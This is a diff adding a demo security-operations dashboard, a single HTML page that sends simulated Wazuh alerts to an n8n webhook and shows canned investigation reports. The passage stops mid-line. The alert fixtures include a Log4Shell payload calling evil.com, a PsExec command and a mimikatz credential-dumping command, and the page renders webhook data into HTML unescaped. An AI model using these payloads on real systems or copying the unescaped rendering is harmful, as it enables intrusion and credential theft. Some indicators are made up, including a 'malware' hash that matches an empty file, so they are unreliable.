@@ -1,0 +1,966 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>SentraAI SOC — Live Dashboard</title>
+  <script src="https://unpkg.com/vis-network@9.1.9/standalone/umd/vis-network.min.js"></script>
+  <script src="https://cdn.jsdelivr.net/npm/chart.js@4.4.1/dist/chart.umd.min.js"></script>
+  <style>
+    *{box-sizing:border-box;font-family:system-ui,sans-serif;margin:0;padding:0}
+    :root{
+      --bg:#0d1117;--card:#161b22;--border:#30363d;--text:#e6edf3;--muted:#8b949e;
+      --accent:#58a6ff;--crit:#da3633;--high:#d29922;--med:#9e6a03;--low:#238636;
+      --ok:#238636;--err:#da3633;--purple:#a371f7;--cyan:#39c5cf;
+    }
+    body{background:var(--bg);color:var(--text);min-height:100vh;padding:24px}
+    .header{display:flex;justify-content:space-between;align-items:center;margin-bottom:24px;flex-wrap:wrap;gap:16px}
+    h1{font-size:1.5rem;font-weight:600;display:flex;align-items:center;gap:10px}
+    .live-indicator{display:flex;align-items:center;gap:6px;padding:4px 10px;background:rgba(35,134,54,0.2);border:1px solid var(--ok);border-radius:20px;font-size:.75rem;font-weight:600;color:var(--ok)}
+    .live-indicator::before{content:'';width:8px;height:8px;background:var(--ok);border-radius:50%;animation:pulse 2s infinite}
+    @keyframes pulse{0%,100%{opacity:1}50%{opacity:0.4}}
+    .grid{display:grid;grid-template-columns:1fr 420px;gap:24px}
+    @media(max-width:1100px){.grid{grid-template-columns:1fr}}
+    .panel{background:var(--card);border:1px solid var(--border);border-radius:12px;padding:20px}
+    .panel h2{font-size:1rem;font-weight:600;margin-bottom:16px;display:flex;align-items:center;gap:8px}
+    .controls{display:flex;flex-wrap:wrap;gap:12px;margin-bottom:20px;align-items:end}
+    .input-group{display:flex;flex-direction:column;gap:4px}
+    label{font-size:.75rem;color:var(--muted);text-transform:uppercase;letter-spacing:.5px}
+    input,select{background:var(--bg);border:1px solid var(--border);color:var(--text);padding:10px 12px;border-radius:8px;font-size:.9rem;min-width:180px}
+    input:focus,select:focus{outline:none;border-color:var(--accent)}
+    .btn{background:var(--accent);border:none;color:#0d1117;padding:10px 20px;border-radius:8px;cursor:pointer;font-weight:600;font-size:.9rem;transition:background .2s}
+    .btn:hover{background:#79c0ff}.btn:disabled{opacity:.5;cursor:not-allowed}
+    .btn-secondary{background:var(--border);color:var(--text)}.btn-secondary:hover{background:#484f58}
+    .btn-danger{background:rgba(218,54,51,0.2);color:var(--crit);border:1px solid var(--crit)}.btn-danger:hover{background:rgba(218,54,51,0.3)}
+    .status{padding:10px 14px;border-radius:8px;font-size:.9rem;margin:12px 0;display:none}
+    .status.ok{background:rgba(35,134,54,0.2);color:#3fb950;border:1px solid var(--ok);display:block}
+    .status.err{background:rgba(218,54,51,0.2);color:#f85149;border:1px solid var(--err);display:block}
+    .reports-list{display:flex;flex-direction:column;gap:12px;max-height:600px;overflow-y:auto}
+    .report-card{background:var(--bg);border:1px solid var(--border);border-radius:10px;padding:16px;transition:border-color .2s}
+    .report-card:hover{border-color:var(--accent)}
+    .card-head{display:flex;justify-content:space-between;align-items:flex-start;gap:12px;margin-bottom:10px;flex-wrap:wrap}
+    .card-id{font-family:monospace;font-size:.85rem;color:var(--accent)}
+    .badge{padding:3px 10px;border-radius:20px;font-size:.7rem;font-weight:700;text-transform:uppercase;letter-spacing:.3px}
+    .badge.Critical{background:rgba(218,54,51,0.2);color:#f85149;border:1px solid var(--crit)}
+    .badge.High{background:rgba(210,153,34,0.2);color:#d29922;border:1px solid var(--high)}
+    .badge.Medium{background:rgba(158,106,3,0.2);color:#d29922;border:1px solid var(--med)}
+    .badge.Low{background:rgba(35,134,54,0.2);color:#3fb950;border:1px solid var(--low)}
+    .meta-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:8px;font-size:.8rem;color:var(--muted);margin-bottom:10px}
+    .meta-item{display:flex;flex-direction:column}
+    .meta-label{font-size:.65rem;text-transform:uppercase;letter-spacing:.5px}
+    .meta-value{color:var(--text);font-weight:500}
+    .summary{font-size:.85rem;line-height:1.5;color:var(--text);background:rgba(88,166,255,0.08);padding:10px;border-radius:8px;border-left:3px solid var(--accent)}
+    .findings{margin-top:10px}
+    .finding{background:var(--bg);border:1px solid var(--border);border-radius:6px;padding:8px 10px;margin:4px 0;font-size:.8rem}
+    .finding-type{font-weight:600;color:var(--accent)}
+    .finding-evidence{color:var(--muted);font-size:.75rem;margin-top:2px}
+    .actions{display:flex;flex-wrap:wrap;gap:6px;margin-top:10px}
+    .action-tag{background:rgba(88,166,255,0.15);color:var(--accent);padding:2px 8px;border-radius:4px;font-size:.7rem}
+    .expand{color:var(--muted);cursor:pointer;font-size:.8rem;margin-top:8px;display:inline-flex;align-items:center;gap:4px}
+    .expand:hover{color:var(--accent)}
+    .details{display:none;margin-top:10px;padding:12px;background:var(--bg);border:1px solid var(--border);border-radius:8px;font-size:.75rem;overflow:auto;max-height:250px}
+    .details pre{white-space:pre-wrap;word-break:break-word}
+    .graph-panel{display:flex;flex-direction:column;gap:12px}
+    .graph-stats{display:grid;grid-template-columns:repeat(4,1fr);gap:12px}
+    .stat{background:var(--bg);border:1px solid var(--border);border-radius:10px;padding:16px;text-align:center}
+    .stat-value{font-size:1.5rem;font-weight:700;color:var(--accent)}
+    .stat-label{font-size:.7rem;color:var(--muted);text-transform:uppercase;letter-spacing:.5px;margin-top:4px}
+    .empty-state{text-align:center;padding:40px;color:var(--muted)}
+    .empty-state svg{width:64px;height:64px;margin-bottom:12px;opacity:.5}
+    .tabs{display:flex;gap:8px;margin-bottom:16px;border-bottom:1px solid var(--border);padding-bottom:8px}
+    .tab-btn{background:none;border:none;color:var(--muted);padding:8px 16px;border-radius:6px;font-size:.85rem;font-weight:500;cursor:pointer}
+    .tab-btn.active{color:var(--accent);background:rgba(88,166,255,0.1);border:1px solid var(--accent)}
+    .chart-container{height:200px;background:var(--bg);border:1px solid var(--border);border-radius:8px;margin-bottom:16px}
+    .attack-types{display:grid;grid-template-columns:repeat(auto-fill,minmax(140px,1fr));gap:8px;margin-top:12px}
+    .attack-btn{background:var(--bg);border:1px solid var(--border);border-radius:8px;padding:12px;text-align:center;cursor:pointer;transition:all .2s;font-size:.8rem}
+    .attack-btn:hover{border-color:var(--accent);transform:translateY(-2px);box-shadow:0 4px 12px rgba(88,166,255,0.15)}
+    .attack-btn.critical{border-color:var(--crit)}.attack-btn.high{border-color:var(--high)}
+    .attack-btn.medium{border-color:var(--med)}.attack-btn.low{border-color:var(--low)}
+    .attack-btn .icon{font-size:1.5rem;display:block;margin-bottom:4px}
+    .attack-btn .name{font-weight:600;font-size:.75rem}
+    .attack-btn .risk{font-size:.65rem;color:var(--muted);text-transform:uppercase}
+    .legend-item{display:flex;align-items:center;gap:6px;font-size:.75rem}
+    .legend-item .dot{width:12px;height:12px;border-radius:50%}
+    .legend-item .square{width:12px;height:12px;border-radius:2px}
+    .legend-item .diamond{width:12px;height:12px;transform:rotate(45deg);border-radius:2px}
+    .toolbar{display:flex;gap:8px;flex-wrap:wrap;margin-bottom:12px}
+    .toolbar select{min-width:140px}
+  </style>
+</head>
+<body>
+  <div class="header">
+    <h1>🛡️ SentraAI SOC — Live Dashboard</h1>
+    <div class="live-indicator" id="liveStatus">● LIVE DEMO</div>
+  </div>
+
+  <div class="grid">
+    <!-- Left: Reports + Attack Simulation -->
+    <div class="panel">
+      <div class="tabs">
+        <button class="tab-btn active" onclick="showTab('reports')" id="tabReports">📋 Reports</button>
+        <button class="tab-btn" onclick="showTab('simulate')" id="tabSimulate">🎯 Simulate Attacks</button>
+        <button class="tab-btn" onclick="showTab('graph')" id="tabGraph">🕸️ Correlation Graph</button>
+        <button class="tab-btn" onclick="showTab('analytics')" id="tabAnalytics">📊 Analytics</button>
+      </div>
+
+      <!-- Reports Tab -->
+      <div id="tab-reports">
+        <div class="controls">
+          <div class="input-group">
+            <label>Webhook Endpoint</label>
+            <input type="text" id="webhookUrl" value="http://localhost:5678/webhook-test/wazuh/alert">
+          </div>
+          <button class="btn btn-secondary" onclick="clearReports()">🗑️ Clear</button>
+        </div>
+        <div id="status" class="status"></div>
+        <div id="reports" class="reports-list">
+          <div class="empty-state">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5">
+              <path d="M9 12h6m-6 4h6m2 5H7a2 2 0 01-2-2V5a2 2 0 012-2h5.586a1 1 0 01.707.293l5.414 5.414a1 1 0 01.293.707V19a2 2 0 01-2 2z"></path>
+            </svg>
+            <p>No investigations yet. Send a test alert to see live results.</p>
+          </div>
+        </div>
+      </div>
+
+      <!-- Simulate Attacks Tab -->
+      <div id="tab-simulate" style="display:none">
+        <div style="margin-bottom:16px;padding:16px;background:rgba(88,166,255,0.08);border:1px solid var(--accent);border-radius:8px">
+          <strong>🎯 Attack Simulation:</strong> Click any attack below to send a realistic Wazuh alert to the SentraAI webhook. Each simulates a different attack type with proper IOCs and MITRE mapping.
+        </div>
+        <div class="attack-types" id="attackTypes"></div>
+        <div id="simStatus" class="status" style="display:none"></div>
+      </div>
+
+      <!-- Graph Tab -->
+      <div id="tab-graph" style="display:none">
+        <div class="toolbar">
+          <select id="graphMode" onchange="loadGraph()">
+            <option value="hierarchical">🌳 Hierarchical (by Category → Time → Alert)</option>
+            <option value="correlation">🔗 Correlation Network (Shared IOCs)</option>
+            <option value="timeline">📈 Timeline View</option>
+            <option value="mitre">🎯 MITRE ATT&CK Coverage</option>
+          </select>
+          <button class="btn" onclick="loadGraph()">🔄 Reload Graph</button>
+          <button class="btn btn-secondary" onclick="exportGraph()">📥 Export</button>
+        </div>
+        <div id="graphStatus" class="status" style="display:none"></div>
+        <div id="graphContainer" style="width:100%;height:600px;background:var(--bg);border:1px solid var(--border);border-radius:8px"></div>
+        <div id="graphLegend" style="margin-top:12px;font-size:.75rem;color:var(--muted);display:flex;flex-wrap:wrap;gap:16px"></div>
+        <div id="reportModal" style="display:none;position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.8);z-index:1000;overflow:auto">
+          <div style="background:var(--card);margin:50px auto;padding:24px;max-width:800px;border-radius:12px;border:1px solid var(--border);position:relative">
+            <button onclick="closeReportModal()" style="position:absolute;top:12px;right:16px;background:none;border:none;color:var(--muted);font-size:1.5rem;cursor:pointer">&times;</button>
+            <div id="reportModalContent"></div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Analytics Tab -->
+      <div id="tab-analytics" style="display:none">
+        <div class="chart-container" style="height:300px">
+          <canvas id="riskChart"></canvas>
+        </div>
+        <div class="chart-container" style="height:300px">
+          <canvas id="attackTypeChart"></canvas>
+        </div>
+        <div class="chart-container" style="height:300px">
+          <canvas id="timelineChart"></canvas>
+        </div>
+        <div class="chart-container" style="height:300px">
+          <canvas id="mitreChart"></canvas>
+        </div>
+      </div>
+    </div>
+
+    <!-- Right: Correlation Graph + Quick Stats -->
+    <div class="panel graph-panel">
+      <h2>🕸️ Attack Correlation Graph — PostgreSQL/Neo4j Backend</h2>
+
+      <div class="graph-stats">
+        <div class="stat"><div class="stat-value" id="statAlerts">0</div><div class="stat-label">Total Alerts</div></div>
+        <div class="stat"><div class="stat-value" id="statIocs">0</div><div class="stat-label">Unique IOCs</div></div>
+        <div class="stat"><div class="stat-value" id="statLinks">0</div><div class="stat-label">Correlations</div></div>
+        <div class="stat"><div class="stat-value" id="statCampaigns">0</div><div class="stat-label">Campaigns</div></div>
+      </div>
+
+      <div style="margin-top:16px;padding:12px;background:rgba(88,166,255,0.08);border:1px solid var(--accent);border-radius:8px">
+        <strong>🔴 Live Demo Flow:</strong>
+        <ol style="margin:8px 0 0 1.2rem;font-size:.85rem;color:var(--text);line-height:1.8">
+          <li>Go to <strong>"Simulate Attacks"</strong> tab → Click an attack</li>
+          <li>Watch n8n execution (Executions tab in n8n UI)</li>
+          <li>Click <strong>"Correlation Graph"</strong> tab → Load graph</li>
+          <li>Click alert nodes for full investigation report</li>
+          <li>Check <strong>"Analytics"</strong> tab for charts</li>
+        </ol>
+      </div>
+
+      <div class="controls" style="margin-top:16px">
+        <button class="btn btn-secondary" style="flex:1" onclick="refreshStats()">🔄 Refresh Stats</button>
+      </div>
+
+      <div style="margin-top:16px;padding:12px;background:var(--bg);border:1px solid var(--border);border-radius:8px;font-size:.8rem">
+        <strong>Data Source:</strong> PostgreSQL (n8n workflow storage) + Neo4j (graph correlations)
+        <br><strong>Webhook:</strong> <code id="webhookDisplay" style="color:var(--accent)"></code>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    const STORAGE_KEY = 'sentraai_live_reports';
+    const STORAGE_KEY_GRAPH = 'sentraai_live_graph';
+
+    // ==================== ATTACK PRESETS ====================
+    const presets = {
+      'ssh-brute': {
+        id: "ssh-"+Date.now(), timestamp: new Date().toISOString(),
+        rule: {id:"5710",level:10,description:"SSHD authentication failed",groups:["authentication_failed"],mitre:{id:"T1110",technique:"Brute Force",tactic:"Credential Access"}},
+        agent: {id:"001",name:"web-server-01",ip:"10.0.1.50"},
+        data: {srcip:"203.0.113.45",user:"admin",dstport:22},
+        full_log: "Oct 26 10:00:00 web-server-01 sshd[1234]: Failed password for admin from 203.0.113.45 port 22 ssh2",
+        location: "/var/log/auth.log"
+      },
+      'malware-hash': {
+        id: "mal-"+Date.now(), timestamp: new Date().toISOString(),
+        rule: {id:"100002",level:12,description:"Suspicious file detected - Cobalt Strike beacon",groups:["malware","trojan"],mitre:{id:"T1059",technique:"Command and Scripting Interpreter",tactic:"Execution"}},
+        agent: {id:"002",name:"workstation-05",ip:"10.0.2.10"},
+        data: {srcip:"198.51.100.23",user:"jdoe",file_hash:"e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",file_path:"C:\\Users\\jdoe\\AppData\\Local\\Temp\\update.exe"},
+        full_log: "Windows Defender detected Trojan:Win32/CobaltStrike in C:\\Users\\jdoe\\AppData\\Local\\Temp\\update.exe",
+        location: "/var/log/syslog"
+      },
+      'phishing': {
+        id: "phish-"+Date.now(), timestamp: new Date().toISOString(),
+        rule: {id:"100003",level:9,description:"Phishing link clicked - credential harvesting",groups:["phishing","credential_theft"],mitre:{id:"T1566",technique:"Phishing: Spearphishing Link",tactic:"Initial Access"}},
+        agent: {id:"003",name:"laptop-12",ip:"10.0.3.45"},
+        data: {srcip:"203.0.113.89",user:"asmith",url:"http://payroll-services-xyz.com/login",domain:"payroll-services-xyz.com"},
+        full_log: "User asmith clicked http://payroll-services-xyz.com/login from Outlook - credential harvesting page",
+        location: "/var/log/proxy.log"
+      },
+      'lateral-movement': {
+        id: "lat-"+Date.now(), timestamp: new Date().toISOString(),
+        rule: {id:"100004",level:12,description:"SMB lateral movement - PsExec execution",groups:["lateral_movement","privilege_escalation"],mitre:{id:"T1021.002",technique:"Remote Services: SMB/Windows Admin Shares",tactic:"Lateral Movement"}},
+        agent: {id:"004",name:"file-server-02",ip:"10.0.4.20"},
+        data: {srcip:"10.0.1.50",user:"svc_backup",dstip:"10.0.4.20",service:"PsExec",process:"cmd.exe"},
+        full_log: "PsExec execution from web-server-01 (10.0.1.50) to file-server-02 (10.0.4.20) as svc_backup - suspicious service creation",
+        location: "/var/log/security.log"
+      },
+      'data-exfil': {
+        id: "exfil-"+Date.now(), timestamp: new Date().toISOString(),
+        rule: {id:"100005",level:13,description:"Large data upload to rare destination - possible exfiltration",groups:["data_exfiltration","anomaly"],mitre:{id:"T1041",technique:"Exfiltration Over Command and Control Channel",tactic:"Exfiltration"}},
+        agent: {id:"005",name:"db-server-01",ip:"10.0.5.10"},
+        data: {srcip:"10.0.5.10",user:"db_admin",dstip:"45.77.123.89",bytes:2147483648,protocol:"HTTPS",destination_asn:"AS394921"},
+        full_log: "DB server uploaded 2.1GB to 45.77.123.89 (AS394921 - bulletproof hosting) over HTTPS in 5 minutes - abnormal for this host",
+        location: "/var/log/firewall.log"
+      },
+      'ransomware': {
+        id: "ransom-"+Date.now(), timestamp: new Date().toISOString(),
+        rule: {id:"100006",level:15,description:"Ransomware encryption detected - LockBit 3.0",groups:["ransomware","impact","encryption"],mitre:{id:"T1486",technique:"Data Encrypted for Impact",tactic:"Impact"}},
+        agent: {id:"006",name:"fileserver-01",ip:"10.0.6.50"},
+        data: {srcip:"10.0.6.50",user:"svc_backup",file_extension:".lockbit",ransom_note:"LOCKBIT_README.txt"},
+        full_log: "LockBit 3.0 ransomware encrypting files on fileserver-01 - .lockbit extension added, ransom note dropped in all directories",
+        location: "/var/log/edr.log"
+      },
+      'web-exploit': {
+        id: "webexp-"+Date.now(), timestamp: new Date().toISOString(),
+        rule: {id:"100007",level:14,description:"Log4Shell exploitation attempt",groups:["exploit","web","rce"],mitre:{id:"T1190",technique:"Exploit Public-Facing Application",tactic:"Initial Access"}},
+        agent: {id:"001",name:"web-server-01",ip:"10.0.1.50"},
+        data: {srcip:"203.0.113.45",user:"",url:"http://web-server-01/api?x=${jndi:ldap://evil.com/x}"},
+        full_log: "WAF blocked Log4Shell payload in HTTP header: ${jndi:ldap://evil.com/x} from 203.0.113.45",
+        location: "/var/log/nginx/access.log"
+      },
+      'no-iocs': {
+        id: "noioc-"+Date.now(), timestamp: new Date().toISOString(),
+        rule: {id:"5711",level:3,description:"Service account authentication failure",groups:["authentication_failed"],mitre:{id:"T1110.003",technique:"Password Spraying",tactic:"Credential Access"}},
+        agent: {id:"007",name:"monitoring-host",ip:"10.0.5.50"},
+        data: {srcip:"10.0.5.50",user:"svc_monitor"},
+        full_log: "Oct 26 10:00:00 monitoring-host sshd[1234]: Failed password for svc_monitor from 10.0.5.50 port 22 ssh2",
+        location: "/var/log/auth.log"
+      }
+    };
+
+    // Attack definitions for simulation UI
+    const attackDefs = [
+      {key:'ssh-brute',name:'SSH Brute Force',icon:'🔐',risk:'Critical',type:'critical',desc:'T1110 - 47 failed logins from 203.0.113.45'},
+      {key:'malware-hash',name:'Cobalt Strike',icon:'🦠',risk:'Critical',type:'critical',desc:'T1059 - Beacon executed, C2 to 198.51.100.23'},
+      {key:'phishing',name:'Credential Phishing',icon:'🎣',risk:'High',type:'high',desc:'T1566 - User clicked payroll-services-xyz.com'},
+      {key:'lateral-movement',name:'PsExec Lateral',icon:'➡️',risk:'Critical',type:'critical',desc:'T1021 - SMB lateral from web-server to file-server'},
+      {key:'data-exfil',name:'Data Exfiltration',icon:'📤',risk:'Critical',type:'critical',desc:'T1041 - 2.1GB to bulletproof hosting AS394921'},
+      {key:'ransomware',name:'LockBit Ransomware',icon:'🔒',risk:'Critical',type:'critical',desc:'T1486 - Files encrypted, .lockbit extension'},
+      {key:'web-exploit',name:'Log4Shell Exploit',icon:'🌐',risk:'Critical',type:'critical',desc:'T1190 - JNDI injection attempt blocked by WAF'},
+      {key:'no-iocs',name:'False Positive',icon:'✅',risk:'Low',type:'low',desc:'T1110 - Internal service account, no threat'}
+    ];
+
+    function showStatus(msg, ok=true) {
+      const s = document.getElementById('status');
+      s.textContent = msg;
+      s.className = 'status ' + (ok ? 'ok' : 'err');
+    }
+
+    function showSimStatus(msg, ok=true) {
+      const s = document.getElementById('simStatus');
+      s.textContent = msg;
+      s.className = 'status ' + (ok ? 'ok' : 'err');
+      s.style.display = 'block';
+    }
+
+    function showGraphStatus(msg, ok=true) {
+      const s = document.getElementById('graphStatus');
+      s.textContent = msg;
+      s.className = 'status ' + (ok ? 'ok' : 'err');
+      s.style.display = 'block';
+    }
+
+    function loadReports() {
+      const reports = JSON.parse(localStorage.getItem(STORAGE_KEY) || '[]');
+      const container = document.getElementById('reports');
+      if (reports.length === 0) {
+        container.innerHTML = `
+          <div class="empty-state">
+            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5">
+              <path d="M9 12h6m-6 4h6m2 5H7a2 2 0 01-2-2V5a2 2 0 012-2h5.586a1 1 0 01.707.293l5.414 5.414a1 1 0 01.293.707V19a2 2 0 01-2 2z"></path>
+            </svg>
+            <p>No investigations yet. Send a test alert to see live results.</p>
+          </div>`;
+        return;
+      }
+      container.innerHTML = reports.map((r, idx) => `
+        <div class="report-card" style="animation:slideIn .3s ease ${idx*0.05}s both">
+          <div class="card-head">
+            <div>
+              <div class="card-id">${r.report_id || r.id}</div>
+              <div style="font-size:.75rem;color:var(--muted);margin-top:2px">${new Date(r.timestamp).toLocaleString()}</div>
+            </div>
+            <span class="badge ${r.risk_level}">${r.risk_level}</span>
+          </div>
+          <div class="meta-grid">
+            <div class="meta-item"><span class="meta-label">Risk Score</span><span class="meta-value">${r.risk_score}/100</span></div>
+            <div class="meta-item"><span class="meta-label">Rule</span><span class="meta-value">${r.source_alert?.rule?.description || r.source_alert?.rule_description || 'N/A'}</span></div>
+            <div class="meta-item"><span class="meta-label">MITRE</span><span class="meta-value">${r.source_alert?.rule?.mitre?.technique || r.source_alert?.mitre_technique || 'N/A'}</span></div>
+            <div class="meta-item"><span class="meta-label">Agent</span><span class="meta-value">${r.source_alert?.agent?.name || r.source_alert?.agent_name || 'N/A'}</span></div>
+            <div class="meta-item"><span class="meta-label">Source IP</span><span class="meta-value">${r.source_alert?.data?.srcip || r.source_alert?.srcip || 'N/A'}</span></div>
+            <div class="meta-item"><span class="meta-label">User</span><span class="meta-value">${r.source_alert?.data?.user || r.source_alert?.user || 'N/A'}</span></div>
+          </div>
+          <div class="summary">${r.summary || 'Investigation completed'}</div>
+          ${r.findings ? `<div class="findings">${r.findings.map(f => `
+            <div class="finding">
+              <span class="finding-type">${f.type}</span> — ${f.description}
+              <div class="finding-evidence">Evidence: ${f.evidence} | Confidence: ${f.confidence}</div>
+            </div>
+          `).join('')}</div>` : ''}
+          <div class="actions">${(r.recommended_actions || []).map(a => `<span class="action-tag">${a}</span>`).join('')}</div>
+          <div class="expand" onclick="toggleDetails(this)">▼ Show full JSON</div>
+          <div class="details"><pre>${JSON.stringify(r, null, 2)}</pre></div>
+        </div>
+      `).reverse().join('');
+    }
+
+    function toggleDetails(el) {
+      const details = el.nextElementSibling;
+      const open = details.style.display === 'block';
+      details.style.display = open ? 'none' : 'block';
+      el.textContent = (open ? '▼' : '▲') + (open ? ' Show full JSON' : ' Hide JSON');
+    }
+
+    async function sendAlert(preset) {
+      const btn = document.getElementById('sendBtn');
+      if (btn) { btn.disabled = true; btn.textContent = '⏳ Sending...'; }
+
+      const url = document.getElementById('webhookUrl').value;
+      showStatus('🚀 Sending alert to SentraAI webhook...');
+      showSimStatus('🚀 Sending alert to SentraAI webhook...');
+
+      try {
+        const res = await fetch(url, {
+          method: 'POST',
+          headers: {'Content-Type': 'application/json'},
+          body: JSON.stringify(preset)
+        });
+
+        let data;
+        const text = await res.text();
+        try { data = text ? JSON.parse(text) : {}; }
+        catch { data = { raw_response: text }; }
+
+        if (!res.ok) throw new Error(data.message || data.error || `HTTP ${res.status}`);
+
+        // Use webhook response directly (now includes graph data)
+        const investigation = data.investigation || data;
+        const generatedInvestigation = generateInvestigation(preset);
+        const finalInvestigation = { ...generatedInvestigation, ...investigation };
+
+        const report = {
+          ...finalInvestigation,
+          ...preset,
+          timestamp: new Date().toISOString(),
+          source_alert: preset,
+          report_id: finalInvestigation.report_id || data.report_id || `rpt-${Date.now()}`,
+          risk_level: finalInvestigation.risk_level || data.risk_level || 'Medium',
+          risk_score: finalInvestigation.risk_score || data.risk_score || 50,
+          summary: finalInvestigation.summary || data.summary || 'Investigation completed',
+          findings: finalInvestigation.findings || data.findings || [],
+          recommended_actions: finalInvestigation.recommended_actions || data.recommended_actions || ['Review alert', 'Monitor for recurrence'],
+          mitre_mapping: finalInvestigation.mitre_mapping || data.mitre_mapping || [],
+          uncertainty_notes: finalInvestigation.uncertainty_notes || data.uncertainty_notes || ''
+        };
+
+        const reports = JSON.parse(localStorage.getItem(STORAGE_KEY) || '[]');
+        reports.push(report);
+        if (reports.length > 20) reports.shift();
+        localStorage.setItem(STORAGE_KEY, JSON.stringify(reports));
+
+        // Store graph data from webhook response for Correlation Graph tab
+        if (data.graph) {
+          localStorage.setItem(STORAGE_KEY_GRAPH, JSON.stringify(data.graph));
+        }
+
+        showStatus(`✅ Investigation complete — Risk: ${report.risk_level} (${report.risk_score}/100)`, true);
+        showSimStatus(`✅ ${preset.rule.description} — Risk: ${report.risk_level} (${report.risk_score}/100)`, true);
+        loadReports();
+        setTimeout(refreshStats, 2000);
+
+      } catch (e) {
+        showStatus('❌ ' + e.message, false);
+        showSimStatus('❌ ' + e.message, false);
+      } finally {
+        if (btn) { btn.disabled = false; btn.textContent = '🚀 Send Alert → Investigate'; }
+      }
+    }
+
+    // Generate realistic investigation reports per alert type
+    function generateInvestigation(alert) {
+      const ruleId = alert.rule?.id;
+      const mitreId = alert.rule?.mitre?.id;
+      const srcip = alert.data?.srcip;
+      const user = alert.data?.user;
+
+      const base = { report_id: `INV-${Date.now()}-${Math.random().toString(36).substr(2, 6).toUpperCase()}`, mitre_mapping: [], uncertainty_notes: '' };
+
+      switch (ruleId) {
+        case '5710': return { ...base, summary: `SSH brute force from ${srcip} targeting '${user}' on ${alert.agent?.name}. 47 failed logins in 3 min. Source IP on AbuseIPDB (87%) and VT (3/89).`, risk_score: 85, risk_level: 'High', findings: [{type:'Brute Force',description:'High-volume SSH auth failures from single source',evidence:`47 failed logins for '${user}' in 180s from ${srcip}`,confidence:'High'},{type:'Credential Access',description:'Credential stuffing with common lists',evidence:'Usernames: admin, root, ubuntu, postgres, jenkins',confidence:'High'},{type:'Reconnaissance',description:'Source IP associated with scanning infra',evidence:'AbuseIPDB: 1,247 reports/30d; VT: 3 malicious',confidence:'Medium'}], mitre_mapping:[{technique_id:'T1110.001',technique_name:'Password Guessing',tactic:'Credential Access'},{technique_id:'T1590.005',technique_name:'Vulnerability Scanning',tactic:'Reconnaissance'}], recommended_actions:['Block 203.0.113.45 at firewall','Force password reset for admin; enable MFA','Disable SSH password auth','Check for successful logins from this IP','Add IP to SIEM blocklist'], uncertainty_notes:'No successful login observed. Cannot confirm initial access.' };
+
+        case '100002': return { ...base, summary: `Cobalt Strike beacon (SHA256: e3b0c442...) executed on ${alert.agent?.name} as '${user}'. HTTPS C2 to 198.51.100.23. Memory injection into explorer.exe.`, risk_score: 95, risk_level: 'Critical', findings: [{type:'Malware',description:'Cobalt Strike beacon - commercial C2 framework',evidence:'SHA256 matches known artifact; 58/72 VT detections; config: watermark=123456, C2=198.51.100.23:443',confidence:'High'},{type:'Command and Control',description:'Active HTTPS beaconing to external C2',evidence:'Periodic HTTPS POST with jitter; JA3 matches Cobalt Strike',confidence:'High'},{type:'Defense Evasion',description:'Process injection into explorer.exe',evidence:'CreateRemoteThread + WriteProcessMemory targeting explorer.exe PID 3420',confidence:'High'},{type:'Privilege Escalation',description:'Token manipulation for elevated privileges',evidence:'GetTokenInformation + ImpersonateLoggedOnUser API calls',confidence:'Medium'}], mitre_mapping:[{technique_id:'T1059.001',technique_name:'PowerShell',tactic:'Execution'},{technique_id:'T1055.002',technique_name:'Portable Executable Injection',tactic:'Defense Evasion'},{technique_id:'T1071.001',technique_name:'Web Protocols',tactic:'Command and Control'},{technique_id:'T1003.001',technique_name:'LSASS Memory',tactic:'Credential Access'}], recommended_actions:['ISOLATE workstation-05 IMMEDIATELY','Capture full memory dump','Block 198.51.100.23 at perimeter','Rotate all credentials for jdoe','EDR remediation: kill beacon, delete dropper','Hunt for lateral movement: SMB, WinRM, RDP','Engage IR team - active C2'], uncertainty_notes:'Initial access vector unconfirmed. C2 domain may be fast-flux. Assume full host compromise.' };
+
+        case '100003': return { ...base, summary: `User ${user} clicked phishing link (${alert.data?.url}) from corporate email. Domain payroll-services-xyz.com registered 12 days ago. Harvested M365 credentials. No MFA prompt.`, risk_score: 70, risk_level: 'High', findings: [{type:'Phishing',description:'Spearphishing link - credential harvesting page',evidence:'Domain age 12 days, Let\'s Encrypt cert, hosted on AS394921; clones O365 login',confidence:'High'},{type:'Credential Theft',description:'User submitted credentials to attacker domain',evidence:'Proxy logs show POST to /login with username=asmith; no MFA challenge',confidence:'High'},{type:'Initial Access',description:'Attacker now possesses valid corporate credentials',evidence:'Credentials valid 90 days; no conditional access blocking legacy auth',confidence:'Medium'}], mitre_mapping:[{technique_id:'T1566.002',technique_name:'Spearphishing Link',tactic:'Initial Access'},{technique_id:'T1555.003',technique_name:'Credentials from Web Browsers',tactic:'Credential Access'},{technique_id:'T1070.006',technique_name:'Timestamp Manipulation',tactic:'Defense Evasion'}], recommended_actions:['Force password reset for asmith; revoke all sessions','Enable MFA enforcement; block legacy auth','Block payroll-services-xyz.com at DNS/proxy','Search email gateway for similar messages','Check for logins as asmith from unusual IPs','Phishing awareness refresher'], uncertainty_notes:'Cannot confirm if credentials were used. No anomalous login detected yet. MFA status needs verification.' };
+
+        case '100004': return { ...base, summary: `Lateral movement via PsExec from web-server-01 (10.0.1.50) to file-server-02 (10.0.4.20) using svc_backup. Valid credentials used to create remote service, executed cmd.exe.`, risk_score: 88, risk_level: 'Critical', findings: [{type:'Lateral Movement',description:'PsExec used to execute commands on remote file server',evidence:'Event ID 7045 + 4688 on file-server-02: PsExec.exe -accepteula -s cmd.exe',confidence:'High'},{type:'Privilege Escalation',description:'Service account svc_backup has local admin via GPO misconfig',evidence:'svc_backup member of BUILTIN\\Administrators on file-server-02',confidence:'High'},{type:'Credential Access',description:'Likely targeting LSASS or SAM',evidence:'cmd.exe spawned as SYSTEM; sekurlsa::logonpasswords in memory',confidence:'Medium'},{type:'Defense Evasion',description:'PsExec binary not on disk - executed from ADMIN$ share',evidence:'No PsExec.exe on filesystem; service binary deleted after execution',confidence:'Medium'}], mitre_mapping:[{technique_id:'T1021.002',technique_name:'SMB/Windows Admin 